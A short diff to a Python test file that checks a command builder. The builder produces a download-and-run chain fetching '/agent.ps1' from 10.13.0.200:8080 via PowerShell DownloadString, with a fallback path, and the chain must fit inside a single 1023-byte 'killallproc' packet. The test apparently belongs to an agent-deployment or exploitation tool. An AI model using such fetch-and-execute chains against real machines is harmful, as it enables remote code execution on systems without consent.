@@ -276,7 +276,7 @@ def test_agent_python_mode():
     # 给了 ps_path 才追加 PowerShell 兜底，且整条链仍塞得进 9030 单包
     fb = AP.build_py_cmd3("10.13.0.200", 8080, ps_path="/agent.ps1")
     assert fb.count("DownloadString") == 1 and "/agent.ps1" in fb, fb
-    assert "|| powershell" in fb, fb
+    assert "|| %SystemRoot%" in fb and "powershell.exe" in fb, fb
     fb_payload = _json.dumps({"type": "killallproc", "cmd1": "", "cmd3": fb},
                              separators=(",", ":"), ensure_ascii=False)
     assert len(fb_payload.encode("utf-8")) <= 1023, len(fb_payload)
